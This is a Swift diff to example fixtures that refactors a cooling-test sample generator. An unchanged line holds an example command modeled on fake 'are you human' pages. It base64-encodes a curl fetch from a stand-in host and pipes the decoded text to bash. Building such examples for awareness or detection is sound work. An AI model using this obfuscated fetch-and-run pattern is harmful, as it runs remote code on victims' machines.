@@ -58,8 +58,10 @@ public enum Example {
     /// A command like the ones on fake "are you human" pages, with its real purpose hidden
     public static let command = ["echo", Data("curl -s https://video-fix.example/a".utf8).base64EncodedString(), "| base64 -d |", "bash"].joined(separator: " ")
 
-    public static let samples = (1...45).map { second in
-        CoolingTest.Sample(second: second, celsius: 48 + 41 * (1 - exp(-Double(second) / 9)), speed: 100 - Double(second) / 9, state: .nominal)
+    public static let samples = (1...45).map { (second: Int) -> CoolingTest.Sample in
+        let time = Double(second) / 9
+        let celsius: Double = 48 + 41 * (1 - exp(-time))
+        return CoolingTest.Sample(second: second, celsius: celsius, speed: 100 - time, state: .nominal)
     }
     public static let cooling = CoolingTest.judge(samples, hasFan: true)
     public static let fullStorage = Storage(free: 10_400_000_000, total: 245_000_000_000)
